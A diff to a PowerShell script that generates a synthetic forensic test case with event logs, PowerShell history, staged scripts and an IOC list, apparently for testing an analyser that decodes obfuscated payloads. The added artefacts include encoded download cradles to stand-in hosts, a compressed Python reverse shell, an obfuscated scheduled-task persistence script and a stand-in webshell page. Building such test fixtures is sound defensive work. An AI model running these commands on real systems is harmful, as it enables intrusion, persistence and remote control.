@@ -131,6 +131,17 @@ $ev += Ev $tTun.AddMinutes(9) 21 $LsmChan $LsmProv $ws $null @{ EventXML = [orde
 $enc = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes("Write-Output 'kape analyser test'"))
 $ev += Ev $tIn.AddMinutes(2) 4688 'Security' $SecProv $ws ([ordered]@{ SubjectUserName = 'jdoe'; NewProcessName = 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'; CommandLine = "powershell.exe -nop -w hidden -enc $enc"; ParentProcessName = 'C:\Windows\explorer.exe' })
 $ev += Ev $tIn.AddMinutes(2).AddSeconds(1) 4104 'Microsoft-Windows-PowerShell/Operational' 'Microsoft-Windows-PowerShell' $ws ([ordered]@{ MessageNumber = '1'; MessageTotal = '1'; ScriptBlockText = "Invoke-WebRequest -Uri http://198.51.100.7/a.ps1 -OutFile C:\Users\Public\a.ps1"; ScriptBlockId = 'a1b2'; Path = '' })
+# Encoded and compressed payloads, decoded statically by the analysis (built from pieces here):
+# an -enc download cradle to a case IOC domain, and a Python one-liner with a zlib reverse shell
+$cradle = 'IEX (New-Object Net.WebClient).Download' + "String('http://evil-c2.example/s.ps1')"
+$enc2 = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($cradle))
+$ev += Ev $tIn.AddMinutes(3) 4688 'Security' $SecProv $ws ([ordered]@{ SubjectUserName = 'jdoe'; NewProcessName = 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'; CommandLine = "powershell.exe -nop -ep bypass -EncodedCommand $enc2"; ParentProcessName = 'C:\Windows\System32\cmd.exe' })
+$pyCode = 'import socket,os;s=socket.socket();s.connect(("203.0.113.45",4446));' + 'os.dup2(s.fileno(),0);os.system("whoami")'
+$zms = New-Object IO.MemoryStream
+$zs = New-Object IO.Compression.ZLibStream($zms, [IO.Compression.CompressionMode]::Compress)
+$zb = [Text.Encoding]::UTF8.GetBytes($pyCode); $zs.Write($zb, 0, $zb.Length); $zs.Close()
+$pyz = [Convert]::ToBase64String($zms.ToArray())
+$ev += Ev $tIn.AddMinutes(3).AddSeconds(30) 4688 'Security' $SecProv $ws ([ordered]@{ SubjectUserName = 'jdoe'; NewProcessName = 'C:\Python312\python.exe'; CommandLine = "python.exe -c `"import base64,zlib;exec(zlib.decompress(base64.b64decode('$pyz')))`""; ParentProcessName = 'C:\Windows\System32\cmd.exe' })
 $ev += Ev $tIn.AddMinutes(4) 4688 'Security' $SecProv $ws ([ordered]@{ SubjectUserName = 'jdoe'; NewProcessName = 'C:\Users\Public\mimikatz.exe'; CommandLine = 'mimikatz.exe exit'; ParentProcessName = 'C:\Windows\System32\cmd.exe' })
 $ev += Ev $tIn.AddMinutes(5) 1116 'Microsoft-Windows-Windows Defender/Operational' 'Microsoft-Windows-Windows Defender' $ws ([ordered]@{ 'Threat Name' = 'HackTool:Win32/Mimikatz.D'; Path = 'file:_C:\Users\Public\m.exe'; 'Detection User' = 'CORP\jdoe'; 'Action Name' = 'Not Applicable' })
 $ev += Ev $tIn.AddMinutes(6) 5007 'Microsoft-Windows-Windows Defender/Operational' 'Microsoft-Windows-Windows Defender' $ws ([ordered]@{ 'Old Value' = ''; 'New Value' = 'HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths\C:\Users\Public = 0x0' })
@@ -277,10 +288,33 @@ C:\PerfLogs\rclone.exe copy C:\Shares\Finance remote:loot
 Get-Process | Sort-Object CPU
 Clear-History
 '@
+$gms = New-Object IO.MemoryStream
+$gz = New-Object IO.Compression.GzipStream($gms, [IO.Compression.CompressionMode]::Compress)
+$gb = [Text.Encoding]::UTF8.GetBytes('Invoke-WebRequest -Uri http://dl.badcdn.example/p2.ps1 -OutFile C:\Users\Public\p2.ps1'); $gz.Write($gb, 0, $gb.Length); $gz.Close()
+$gzb64 = [Convert]::ToBase64String($gms.ToArray())
+$psHist += "`n" + '$d=New-Object IO.Compression.GzipStream([IO.MemoryStream][Convert]::FromBase64String(''' + $gzb64 + '''),[IO.Compression.CompressionMode]::Decompress)'
 foreach ($r in (Join-Path $kape 'WS01\C'), (Join-Path $CaseFolder 'Decompressed\WS01\C')) {
     $p = Join-Path $r 'Users\jdoe\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine'
     New-Dir $p | Out-Null
     Set-Content -Path (Join-Path $p 'ConsoleHost_history.txt') -Value $psHist -Encoding UTF8
+}
+# Script files in staging folders, and a webshell page in the web root
+$chars = (([int[]][char[]]'schtasks') | ForEach-Object { "[char]$_" }) -join '+'
+$updatePs1 = @"
+# updater
+`$t = ("{1}{0}" -f 'Request','Invoke-Web')
+& `$t -Uri http://evil-c2.example/u.ps1 -OutFile C:\ProgramData\u.ps1
+& ($chars) /create /tn Updater /tr 'powershell -w hidden -f C:\ProgramData\u.ps1' /sc onlogon
+"@
+# Harmless stand-in for a webshell: starts notepad with a value from the request
+$aspx = '<%@ Page Language="C#" %><% System.Diagnostics.Process.' + 'Start("notepad.exe", Request["f"]); %>'
+foreach ($r in (Join-Path $kape 'WS01\C'), (Join-Path $CaseFolder 'Decompressed\WS01\C')) {
+    $pd = New-Dir (Join-Path $r 'ProgramData\Updater')
+    Set-Content -Path (Join-Path $pd 'update.ps1') -Value $updatePs1 -Encoding UTF8
+    $tmp = New-Dir (Join-Path $r 'Users\jdoe\AppData\Local\Temp')
+    Set-Content -Path (Join-Path $tmp 'cleanup.bat') -Value '@echo off', 'del /q %TEMP%\*.log' -Encoding ASCII
+    $wr = New-Dir (Join-Path $r 'inetpub\wwwroot')
+    Set-Content -Path (Join-Path $wr 'help.aspx') -Value $aspx -Encoding UTF8
 }
 
 # SQLECmd browser history and downloads (Chrome)
@@ -422,6 +456,7 @@ hxxp://198.51.100[.]7/a.ps1
 d2c5a7e4a1d6b5f0c3e8b9a7f6e5d4c3b2a1f0e9 # rclone.exe
 file:m.exe
 user:support
+evil-c2[.]example # C2 domain, only seen encoded
 '@ | Set-Content -Path (Join-Path $CaseFolder 'iocs.txt') -Encoding UTF8
 
 Write-Host "Test case written to $CaseFolder"
